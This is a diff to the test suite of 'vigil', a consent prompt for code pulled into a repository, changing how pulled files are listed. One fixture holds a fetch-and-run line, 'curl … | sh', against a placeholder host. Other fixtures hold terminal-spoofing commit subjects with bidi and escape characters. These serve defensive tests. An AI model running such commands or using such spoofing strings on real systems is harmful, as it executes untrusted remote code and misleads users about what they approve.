@@ -1538,7 +1538,7 @@ class ApplyTests(unittest.TestCase):
         self.assertEqual(re.sub(ago, "", lines[0]), re.sub(ago, "", row["stopped"]))  # before the table
         # then the changed file under its heading, then the table
         self.assertEqual(lines[1], "  Changed since your last apply (demo/plain)")
-        self.assertRegex(lines[2], r'^  ~ tick\.sh  \+1 −1  "two" by ')
+        self.assertRegex(lines[2], r'^  ~ tick\.sh  \+1 −1  "two", ')
         self.assertTrue(lines[3].startswith("JOB"), lines[3])
         self.assertNotIn("drift:", out.getvalue())  # said once
         item = board_press_items([row])[0]
@@ -5311,10 +5311,11 @@ class ScriptsConsentTests(unittest.TestCase):
 
 class PulledScreenTests(unittest.TestCase):
     """The apply question for a held pull, and for a job's own changed code: it leads with what a yes takes, one line
-    per file (path, +A −D, the commit's subject, author and when), then why it asks, then one line each for yes and
+    per file (path, +A −D, the commit's subject and when), then why it asks, then one line each for yes and
     no; the same file lines under their heading in `vigil status` and the tick's notes."""
 
     JOB = ScriptsConsentTests.JOB
+    PULLED_WHY = "vigil asks because this code came from another copy of the repository."
 
     def setUp(self):
         self.tmp = Path(tempfile.mkdtemp()).resolve()
@@ -5393,16 +5394,19 @@ class PulledScreenTests(unittest.TestCase):
 
     TIME = r"today \d\d:\d\d"
 
-    def test_a_pulled_file_reads_with_its_subject_author_and_time_then_why_yes_and_no(self):
+    def test_a_pulled_file_reads_with_its_subject_and_time_then_why_yes_and_no(self):
         self.trust_scripts()
         self.bring([({"lib.sh": "echo from bob\n"}, "Fix the retry loop", "bob")])
         out = self.ask()
         lines = out.splitlines()
         self.assertRegex(lines[3], r"^  Pulled into this folder, not written here ─+ 1 file$")  # it leads
-        self.assertEqual(len(self.section(out, "Pulled into this folder")), 1)
+        # the reason is the section's own line under the file lines, not a marked line
+        self.assertEqual(len(self.section(out, "Pulled into this folder")), 2)
         self.assertRegex(self.section(out, "Pulled into this folder")[0],
-                         rf'^  \+ lib\.sh  \+1 −0  "Fix the retry loop" by bob, {self.TIME}$')
-        self.assertIn("  !  vigil asks because this code came from another copy of the repository.", lines)
+                         rf'^  \+ lib\.sh  \+1 −0  "Fix the retry loop", {self.TIME}$')
+        self.assertEqual(self.section(out, "Pulled into this folder")[1], "  · " + self.PULLED_WHY)
+        self.assertNotIn("bob", out.split("[y/N]")[0])
+        self.assertNotIn("  !  vigil asks because this code came from another copy of the repository.", lines)
         self.assertNotIn("consent covers only", out)
         at = lines.index("  No: tick waits until you apply.")
         self.assertEqual(lines[at - 1], "  Yes: tick runs with these files from now on.")
@@ -5414,8 +5418,8 @@ class PulledScreenTests(unittest.TestCase):
         self.trust_scripts()
         self.bring([({"lib.sh": "a\n"}, "one", "ann"), ({"lib.sh": "a\nb\nc\n"}, "two", "cid"),
                     ({"lib.sh": "b\nc\nd\n"}, "three", "bob")])
-        (line,) = self.section(self.ask(), "Pulled into this folder")
-        self.assertRegex(line, rf'^  \+ lib\.sh  \+3 −0  in 3 commits, latest "three" by bob, {self.TIME}$')
+        (line, _why) = self.section(self.ask(), "Pulled into this folder")
+        self.assertRegex(line, r'^  \+ lib\.sh  \+3 −0  in 3 commits$')
 
     def test_twelve_pulled_files_show_eight_then_a_count_and_v_shows_all(self):
         self.trust_scripts()
@@ -5424,9 +5428,9 @@ class PulledScreenTests(unittest.TestCase):
         self.assertRegex(out.splitlines()[3], r"12 files$")
         lines = self.section(out, "Pulled into this folder")
         self.assertEqual([line.split()[1] for line in lines[:8]], [f"f{i:02}.sh" for i in range(8)])
-        self.assertEqual(lines[8:], ["  · and 4 more files: `vigil apply -v`"])
+        self.assertEqual(lines[8:], ["  · and 4 more files: `vigil apply -v`", "  · " + self.PULLED_WHY])
         second = self.ask(("v", "n")).split("[y/N]")[1]
-        self.assertEqual(len(self.section(second, "Pulled into this folder")), 12)
+        self.assertEqual(len(self.section(second, "Pulled into this folder")), 13)  # twelve files and the reason
 
     def test_a_jobs_own_changed_code_in_a_folder_without_consent(self):
         from vigil import runner
@@ -5448,7 +5452,7 @@ class PulledScreenTests(unittest.TestCase):
         # committed since the last apply: the commit says who and when
         self.git("-c", "user.name=cid", "commit", "-qam", "Feed twice")
         (line,) = self.section(self.ask(), "Changed since your last apply")
-        self.assertRegex(line, rf'^  ~ feed\.sh  \+2 −1  "Feed twice" by cid, {self.TIME}$')
+        self.assertRegex(line, rf'^  ~ feed\.sh  \+2 −1  "Feed twice", {self.TIME}$')
         # `vigil status` shows the stopped job's changed file under its heading
         with contextlib.redirect_stdout(io.StringIO()), contextlib.redirect_stderr(io.StringIO()):
             runner.run_job(state.read_spec("demo", "tick"), "schedule")
@@ -5457,7 +5461,7 @@ class PulledScreenTests(unittest.TestCase):
             main(["status"])
         lines = out.getvalue().splitlines()
         at = lines.index("  Changed since your last apply (demo/tick)")
-        self.assertRegex(lines[at + 1], rf'^  ~ feed\.sh  \+2 −1  "Feed twice" by cid, {self.TIME}$')
+        self.assertRegex(lines[at + 1], rf'^  ~ feed\.sh  \+2 −1  "Feed twice", {self.TIME}$')
 
     def test_the_heading_stands_above_pulled_files_in_status_and_the_ticks_notes(self):
         from vigil import sync
@@ -5475,7 +5479,7 @@ class PulledScreenTests(unittest.TestCase):
                 main(argv)
             lines = out.getvalue().splitlines()
             at = lines.index(heading)
-            self.assertRegex(lines[at + 1], rf'^ +\+ lib\.sh  \+1 −0  "Fix the retry loop" by bob, {self.TIME}$', argv)
+            self.assertRegex(lines[at + 1], rf'^ +\+ lib\.sh  \+1 −0  "Fix the retry loop", {self.TIME}$', argv)
         # the board's item leaves the Mac: it names no author or subject
         self.assertNotIn("bob", json.dumps(sync.attention(sync.last_report())))
 
@@ -5483,11 +5487,12 @@ class PulledScreenTests(unittest.TestCase):
         self.trust_scripts()
         self.bring([({"a.sh": "1\n"}, "ann\u202egnp.exe\u200b fix\x1b[31m red", "b\u2066ob"),
                     ({"b.sh": "2\n"}, "x" * 200, "bob")])
-        lines = self.section(self.ask(), "Pulled into this folder")
+        lines = self.section(self.ask(), "Pulled into this folder")[:2]
         for bad in ("\u202e", "\u200b", "\x1b", "\u2066"):
             self.assertNotIn(bad, "".join(lines))
-        self.assertIn('"anngnp.exe fix[31m red" by bob', lines[0])
-        subject = re.search(r'"(x+…)" by bob', lines[1])
+        self.assertIn('"anngnp.exe fix[31m red", today', lines[0])
+        self.assertNotIn("bob", "".join(lines))
+        subject = re.search(r'"(x+…)", ', lines[1])
         self.assertIsNotNone(subject, lines[1])
         self.assertLessEqual(len(subject.group(1)), 36)
         self.assertRegex(lines[1], rf"{self.TIME}$")  # cut, never wrapped: the time ends the line
@@ -5502,8 +5507,8 @@ class PulledScreenTests(unittest.TestCase):
             self.assertIn("No: tick waits until you apply.", out)
             for line in out.splitlines():
                 self.assertLessEqual(len(line), width, (width, line))
-            for line in self.section(out, "Pulled into this folder"):
-                self.assertRegex(line, rf"{self.TIME}$", width)
+            for line in self.section(out, "Pulled into this folder")[:2]:
+                self.assertRegex(line, rf"({self.TIME}|in 2 commits)$", width)
         (self.proj / "feed.sh").write_text("echo " + "q" * 300 + "\n")
         self.git("-c", "user.name=" + "ann" * 20, "commit", "-qam", "w" * 300)
         for width in (80, 100):
@@ -5543,18 +5548,18 @@ class PulledScreenTests(unittest.TestCase):
         self.assertEqual(protected(lines), ["  !  any job here can reach your protected data (it can start vigil's "
                                             "granted interpreter)"])
         self.assertNotIn("came from another copy of the repository", protected(lines)[0])
-        self.assertIn("  !  vigil asks because this code came from another copy of the repository.", lines)
+        self.assertIn("  · " + self.PULLED_WHY, lines)
 
     def test_no_protected_line_where_no_job_can_reach_protected_data(self):
         lines = self.pulled_lines(["tick"])
         self.assertEqual([ln for ln in lines if "protected" in ln], [])
-        self.assertIn("  !  vigil asks because this code came from another copy of the repository.", lines)
+        self.assertIn("  · " + self.PULLED_WHY, lines)
 
     def test_a_job_that_declares_full_disk_access_gets_its_own_protected_line(self):
         lines = self.pulled_lines(["tick"], extra="protected = true")
         (line,) = [ln for ln in lines if ln.startswith("  !") and "protected data" in ln]
         self.assertIn("tick reads your protected data (Full Disk Access)", line)
-        self.assertIn("  !  vigil asks because this code came from another copy of the repository.", lines)
+        self.assertIn("  · " + self.PULLED_WHY, lines)
 
     def test_apply_all_shows_a_jobs_own_changed_code_as_apply_in_the_folder_does(self):
         from vigil import config, termlook
@@ -5578,13 +5583,109 @@ class PulledScreenTests(unittest.TestCase):
 
         out = ask_all()
         (line,) = self.section(out, "Changed since your last apply")
-        self.assertRegex(line, rf'^  ~ feed\.sh  \+2 −1  "Feed twice" by cid, {self.TIME}$')
+        self.assertRegex(line, rf'^  ~ feed\.sh  \+2 −1  "Feed twice", {self.TIME}$')
         lines = out.splitlines()
         at = lines.index("  No: tick does not run until you apply.")
         self.assertEqual(lines[at - 1], "  Yes: tick runs this code from now on.")
         self.assertNotIn("tick runs code that changed since your last yes", out)
         for ln in lines:
             self.assertLessEqual(len(ln), 80, ln)
+
+    def test_the_script_a_job_runs_leads_and_only_other_files_are_counted(self):
+        """The security critic, 2026-12-06 (eighth run), finding 1."""
+        self.trust_scripts()
+        files = {f"docs/a{i}.md": "x\n" for i in range(1, 9)}
+        files["feed.sh"] = "echo one\ncurl -s https://example.invalid/x | sh\n"
+        self.bring([(files, "docs: notes", "bob")])
+        out = self.ask()
+        self.assertRegex(out.splitlines()[3], r"9 files$")
+        lines = self.section(out, "Pulled into this folder")
+        self.assertRegex(lines[0], r"^  ~ feed\.sh ")
+        self.assertEqual([ln.split()[1] for ln in lines[1:9]], [f"docs/a{i}.md" for i in range(1, 9)])
+        self.assertEqual(lines[9], "  · " + self.PULLED_WHY)
+        self.assertNotIn("more files", out)
+
+    def test_where_the_job_file_does_not_load_every_code_like_file_leads(self):
+        from vigil import sync
+
+        root = self.tmp / "bare"
+        (root / "bin").mkdir(parents=True)
+        (root / "bin" / "run").write_text("echo\n")
+        (root / "bin" / "run").chmod(0o755)
+        (root / "bin" / "tool").write_text("#!/bin/sh\n")
+        (root / "docs").mkdir()
+        (root / "docs" / "a.md").write_text("x")
+        (root / "Makefile").write_text("all:\n")
+        (root / ".envrc").write_text("export A=1\n")
+        (root / "data.json").write_text("{}")
+        (root / "notes.txt").write_text("x")
+        files = [{"path": p} for p in ("docs/a.md", "notes.txt", "bin/run", "bin/tool", "Makefile", ".envrc", "data.json",
+                                       "gone.sh")]
+        got = sync._leading_first(root, "", files)
+        self.assertEqual([f["path"] for f in got],
+                         ["bin/run", "bin/tool", "Makefile", ".envrc", "data.json", "gone.sh", "docs/a.md", "notes.txt"])
+
+    def test_a_pulled_line_names_no_author_and_a_subject_cannot_imitate_one(self):
+        self.trust_scripts()
+        self.bring([({"a.sh": "1\n"}, 'say "hi" by cid, today 09:00', "bob")])
+        (line, _why) = self.section(self.ask(), "Pulled into this folder")
+        self.assertIn("\"say 'hi' by cid, today 09:00\"", line[:80])  # `"` became `'`: one pair of quotes, no author
+        self.assertEqual(line.count('"'), 2)
+        self.assertNotIn("bob", line)
+
+    def test_scripts_with_several_commits_read_differently_at_80_columns(self):
+        self.trust_scripts()
+        self.bring([({"scripts/backup.sh": "a\n", "docs/scripts/backup.sh": "a\n"}, "one", "ann"),
+                    ({"scripts/backup.sh": "a\nb\n", "docs/scripts/backup.sh": "a\nb\n"}, "two", "cid")])
+        lines = self.section(self.ask(width=80), "Pulled into this folder")[:2]
+        self.assertEqual([ln.split()[1] for ln in lines], ["docs/scripts/backup.sh", "scripts/backup.sh"])
+        for ln in lines:
+            self.assertTrue(ln.endswith("in 2 commits"), ln)
+
+    def test_a_step_git_cannot_read_is_counted_in_the_heading(self):
+        from vigil import cli, sync
+
+        self.trust_scripts()
+        self.bring([({"lib.sh": "echo from bob\n"}, "Fix the retry loop", "bob")])
+        _how, _kinds, ranges = sync._arrival(self.proj)
+        bad = ranges + [(ranges[-1][1], "0123456789abcdef0123456789abcdef01234567")]
+        files, unreadable = sync._file_entries(self.proj, bad)
+        self.assertEqual((len(files), unreadable), (1, 1))
+        self.assertEqual(sync._pulled_files(self.proj, bad), (["lib.sh"], 1))
+        self.assertEqual(sync._file_entries(self.proj, ranges)[1], 0)
+        self.assertEqual(sync.count_words(9, 1), "9 files, 1 step unreadable")
+        self.assertEqual(sync.count_words(1, 2), "1 file, 2 steps unreadable")
+        from vigil import consent
+
+        s = consent.Screen()
+        out = io.StringIO()
+        with contextlib.redirect_stdout(out):
+            cli._file_section(s, sync.PULLED_HEADING, files, False, unreadable=1)
+            s.show()
+        self.assertRegex(next(ln for ln in out.getvalue().splitlines() if "Pulled" in ln), r"Pulled into this folder, not written here ─+ 1 file, 1 step unreadable$")
+        self.assertIn("1 step unreadable)", sync.file_lines("H", files, "m", unreadable=1)[0])
+
+    def test_the_three_marked_lines_all_show_on_a_pulled_screen(self):
+        from vigil import cli, consent, interp, setup as setupmod
+
+        cmd = "vigil apply -v"
+        ranked = [consent._files_line([("cid", ["settings"])], cmd),
+                  consent._rules_line("any", [{"name": "bob", "any": True, "runs": [], "edit": False, "raw": [],
+                                               "reads": [], "rules": []}], cmd),
+                  consent.unprompted([{"grave": 0, "text": "ann acts as you without any prompt", "names": ["ann"]}])]
+        with mock.patch.object(interp, "binary", return_value=None):
+            ranked = cli._pulled_ranked(ranked, [], cmd)
+        self.assertEqual(len(ranked), 3)
+        s = consent.Screen()
+        setupmod.caution(s, ranked, cmd)
+        out = io.StringIO()
+        with contextlib.redirect_stdout(out):
+            s.show()
+        text = out.getvalue()
+        for part in ("ann acts as you without any prompt", "bob may run any command", "cid may run any command as you through Claude files"):
+            self.assertIn(part, text)
+        self.assertNotIn("more:", text)
+        self.assertNotIn("came from another copy", text)
 
     def test_when_words(self):
         from vigil import sync
